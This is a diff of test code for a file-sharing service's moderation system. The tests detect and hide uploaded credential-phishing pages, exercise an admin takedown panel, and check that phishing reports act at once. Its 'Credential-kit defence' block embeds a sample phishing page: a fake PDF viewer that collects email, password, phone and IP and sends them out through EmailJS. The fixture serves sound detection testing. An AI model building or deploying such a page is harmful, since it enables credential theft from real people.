@@ -522,7 +522,8 @@ describe("Oh My Share worker", () => {
 		expect(abuse.status).toBe(200);
 		expect(await abuse.text()).toContain("/api/report");
 
-		// A single report no longer takes content down; it takes three distinct reporters.
+		// One report on innocuous content no longer takes it down; phishing reports are
+		// corroborated by a content scan instead (see the incident test below).
 		const report = await fetchWorker(
 			new Request("http://example.com/api/report", {
 				method: "POST",
@@ -3060,5 +3061,248 @@ describe("Path normalisation", () => {
 		expect(normalizePath("/avatar/user123.svg")).toBe("/avatar/_image");
 		expect(normalizePath("/oauth/authorize")).toBe("/oauth/_flow");
 		expect(normalizePath("/random")).toBe("/other");
+	});
+});
+
+describe("Credential-kit defence (Incident 41861a7713)", () => {
+	// Shape of the page Google flagged on 2026-11-18: a fake "Adobe PDF online"
+	// viewer whose form has no action at all. Values were exfiltrated by EmailJS
+	// and the visitor's IP was captured through l2.io.
+	const emailJsKit = `<html><head><title>Pdf</title>
+		<script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+		<script src="https://l2.io/ip.js?var=userip"></script></head>
+		<body><form method="post" action="#">
+		<input autocomplete="off" name="ip" id="ip" value="" hidden />
+		<input autocomplete="off" name="browserVersion" id="browserVersion" value="" hidden />
+		<input autocomplete="off" name="dir" id="dir" value="" hidden />
+		<input name="yasse" placeholder="Enter Email Address" type="email" required />
+		<input name="yasspp" placeholder="Password" type="password" required />
+		<input name="fon" placeholder="Enter Phone Number" type="text" required />
+		<input type="submit" value="View Document" /></form>
+		<script>emailjs.init("pk_x"); emailjs.send("service_wxi8hst", "template_iasznqr", {});</script>
+		</body></html>`;
+
+	it("flags the EmailJS PDF kit even though the form has no action", async () => {
+		const { screenUpload } = await import("../src/moderation.js");
+		const screen = screenUpload({ html: emailJsKit, filename: "ATTACHED DOC(2).html" });
+		expect(screen.suspicious).toBe(true);
+		expect(screen.reason).toMatch(/EmailJS|emailjs/i);
+	});
+
+	it("flags the kit by hidden victim-fingerprinting fields when the scripts are stripped", async () => {
+		const { screenUpload } = await import("../src/moderation.js");
+		const noScript = emailJsKit.replace(/<script[\s\S]*?<\/script>/gi, "");
+		const screen = screenUpload({ html: noScript, filename: "invoice.html" });
+		expect(screen.suspicious).toBe(true);
+		expect(screen.reason).toMatch(/collects/i);
+	});
+
+	it("flags kit filenames next to a password field", async () => {
+		const { screenUpload } = await import("../src/moderation.js");
+		const plain = `<form action="/login"><input type="password" name="pw"></form>`;
+		expect(screenUpload({ html: plain, filename: "ATTACHED DOC(3).html" }).suspicious).toBe(true);
+		expect(screenUpload({ html: plain, filename: "my-demo.html" }).suspicious).toBe(false);
+	});
+
+	it("still lets an ordinary password demo through", async () => {
+		const { screenUpload } = await import("../src/moderation.js");
+		const demo = `<html><body><h1>Login form demo</h1>
+			<form action="/api/demo-login" method="post">
+				<input type="password" name="pw"><button>Sign in</button>
+			</form></body></html>`;
+		expect(screenUpload({ html: demo, filename: "demo.html" }).suspicious).toBe(false);
+	});
+
+	it("hides an uploaded .html attachment, not only pasted code", async () => {
+		// This is the hole that let 41861a7713 live: the multipart branch streamed
+		// straight to R2, so the screen never saw the bytes.
+		const form = new FormData();
+		form.append("file", new File([emailJsKit], "ATTACHED DOC(2).html", { type: "text/html" }));
+		const response = await fetchWorker(
+			new Request("http://example.com/api/upload", {
+				method: "POST",
+				headers: { Origin: "http://example.com" },
+				body: form,
+			})
+		);
+		expect(response.status).toBe(200);
+		const { id } = await response.json();
+
+		const row = await env.DB.prepare("SELECT reported_at FROM files WHERE id = ?")
+			.bind(id)
+			.first();
+		expect(row.reported_at).toBeGreaterThan(0);
+		const view = await fetchWorker(new Request(`http://example.com/view/${id}`));
+		expect(view.status).toBe(451);
+
+		const audit = await env.DB.prepare(
+			"SELECT action, actor FROM moderation_log WHERE file_id = ? ORDER BY id DESC LIMIT 1"
+		)
+			.bind(id)
+			.first();
+		expect(audit.action).toBe("auto_hide");
+		expect(audit.actor).toContain("scanner");
+	});
+});
+
+describe("Admin takedown box", () => {
+	it("parses a pasted Search Console URL, internal path or bare ID", async () => {
+		const { parseContentRef } = await import("../src/handlers/admin.js");
+		expect(parseContentRef("https://openanthropic.com/view/41861a7713")).toBe("41861a7713");
+		expect(parseContentRef("  https://www.openanthropic.com/view/AB12cd  ")).toBe("ab12cd");
+		expect(parseContentRef("/gallery/abc123")).toBe("abc123");
+		expect(parseContentRef("/s/site123/")).toBe("site123");
+		expect(parseContentRef("/edit/tok123?token=t")).toBe("tok123");
+		expect(parseContentRef("https://openanthropic.com/abuse?id=abc123")).toBe("abc123");
+		expect(parseContentRef("41861a7713")).toBe("41861a7713");
+		expect(parseContentRef("not a link")).toBe("");
+		expect(parseContentRef("")).toBe("");
+	});
+
+	it("takes a page down from the URL alone and records who did it", async () => {
+		const now = Math.floor(Date.now() / 1000);
+		const adminEnv = new Proxy(env, {
+			get(target, prop) {
+				if (prop === "ADMIN_EMAILS") return "sec@openanthropic.com";
+				return Reflect.get(target, prop);
+			},
+		});
+
+		const register = await fetchWorker(
+			new Request("http://example.com/api/auth/register", {
+				method: "POST",
+				headers: {
+					"Content-Type": "application/json",
+					Origin: "http://example.com",
+					"CF-Connecting-IP": "198.51.100.60",
+				},
+				body: JSON.stringify({ email: "sec@openanthropic.com", password: "Passw0rd123" }),
+			}),
+			adminEnv
+		);
+		expect(register.status).toBe(201);
+		const adminCookie = (register.headers.get("set-cookie") || "").split(";")[0];
+
+		await env.MY_BUCKET.put("quickdown001", "<h1>looks fine to the scanner</h1>");
+		await env.DB.prepare(
+			"INSERT INTO files (id, filename, created_at, edit_token, updated_at, published_at) VALUES (?, ?, ?, ?, ?, 0)"
+		)
+			.bind("quickdown001", "quickdown001.html", now, "edt_quick", now)
+			.run();
+
+		const action = (target, value, cookie, origin) =>
+			fetchWorker(
+				new Request("http://example.com/api/admin/content", {
+					method: "POST",
+					headers: {
+						"Content-Type": "application/x-www-form-urlencoded",
+						Origin: origin,
+						Cookie: cookie,
+					},
+					body: new URLSearchParams({ target, action: value, reason: "GSC notice" }).toString(),
+				}),
+				adminEnv
+			);
+
+		expect((await action("https://openanthropic.com/view/quickdown001", "hide", adminCookie, "https://evil.example")).status).toBe(403);
+
+		const hidden = await action(
+			"https://openanthropic.com/view/quickdown001",
+			"hide",
+			adminCookie,
+			"http://example.com"
+		);
+		expect(hidden.status).toBe(303);
+		expect(hidden.headers.get("location")).toContain("done=hidden");
+
+		const row = await env.DB.prepare("SELECT reported_at FROM files WHERE id = ?")
+			.bind("quickdown001")
+			.first();
+		expect(row.reported_at).toBeGreaterThan(0);
+		const view = await fetchWorker(new Request("http://example.com/view/quickdown001"));
+		expect(view.status).toBe(451);
+
+		const audit = await env.DB.prepare(
+			"SELECT action, actor, reason FROM moderation_log WHERE file_id = ? ORDER BY id DESC LIMIT 1"
+		)
+			.bind("quickdown001")
+			.first();
+		expect(audit.action).toBe("hide");
+		expect(audit.actor).toBe("sec@openanthropic.com");
+		expect(audit.reason).toContain("GSC");
+
+		// The panel the operator uses instead of asking for a deploy.
+		const panel = await fetchWorker(
+			new Request("http://example.com/admin?lang=zh", { headers: { Cookie: adminCookie } }),
+			adminEnv
+		);
+		expect(panel.status).toBe(200);
+		const panelHtml = await panel.text();
+		expect(panelHtml).toContain("安全与下架");
+		expect(panelHtml).toContain("/api/admin/content");
+		expect(panelHtml).toContain("quickdown001");
+
+		const restored = await action("quickdown001", "restore", adminCookie, "http://example.com");
+		expect(restored.status).toBe(303);
+		const afterRestore = await env.DB.prepare("SELECT reported_at FROM files WHERE id = ?")
+			.bind("quickdown001")
+			.first();
+		expect(afterRestore.reported_at).toBeNull();
+		expect((await fetchWorker(new Request("http://example.com/view/quickdown001"))).status).toBe(200);
+
+		const badRef = await action("https://example.com/not-a-share", "hide", adminCookie, "http://example.com");
+		expect(badRef.status).toBe(303);
+		expect(badRef.headers.get("location")).toContain("done=badref");
+	});
+});
+
+describe("Community phishing report acts without waiting", () => {
+	const emailJsKit = `<html><body><form method="post" action="#">
+		<input type="password" name="pw" required>
+		<script>emailjs.init("pk_x");</script></form></body></html>`;
+
+	it("hides a stored kit as soon as one phishing report arrives", async () => {
+		const now = Math.floor(Date.now() / 1000);
+		// Simulates content stored before the scanner existed: live, unreported.
+		await env.MY_BUCKET.put("storedphish01", emailJsKit);
+		await env.DB.prepare(
+			"INSERT INTO files (id, filename, created_at, edit_token, updated_at, published_at, report_count) VALUES (?, ?, ?, ?, ?, 0, 0)"
+		)
+			.bind("storedphish01", "ATTACHED DOC(2).html", now, "edt_stored", now)
+			.run();
+
+		const view = await fetchWorker(new Request("http://example.com/view/storedphish01"));
+		expect(view.status).toBe(200);
+
+		const report = await fetchWorker(
+			new Request("http://example.com/api/report", {
+				method: "POST",
+				headers: {
+					"Content-Type": "application/json",
+					Origin: "http://example.com",
+					"CF-Connecting-IP": "203.0.113.77",
+				},
+				body: JSON.stringify({ id: "storedphish01", reason: "phishing" }),
+			})
+		);
+		expect(report.status).toBe(200);
+		expect(await report.json()).toMatchObject({ ok: true, hidden: true });
+		expect((await fetchWorker(new Request("http://example.com/view/storedphish01"))).status).toBe(451);
+	});
+
+	it("hourly sweep catches a kit that slipped through at upload time", async () => {
+		const now = Math.floor(Date.now() / 1000);
+		await env.MY_BUCKET.put("sweepkit0001", emailJsKit);
+		await env.DB.prepare(
+			"INSERT INTO files (id, filename, created_at, edit_token, updated_at, published_at, report_count) VALUES (?, ?, ?, ?, ?, 0, 0)"
+		)
+			.bind("sweepkit0001", "sweepkit0001.html", now + 1000, "edt_sweep", now + 1000)
+			.run();
+
+		const { sweepRecentUploads } = await import("../src/handlers/monitor.js");
+		const result = await sweepRecentUploads(env);
+		expect(result.hidden).toBeGreaterThanOrEqual(1);
+		expect(result.hits.map((hit) => hit.id)).toContain("sweepkit0001");
+		expect((await fetchWorker(new Request("http://example.com/view/sweepkit0001"))).status).toBe(451);
 	});
 });
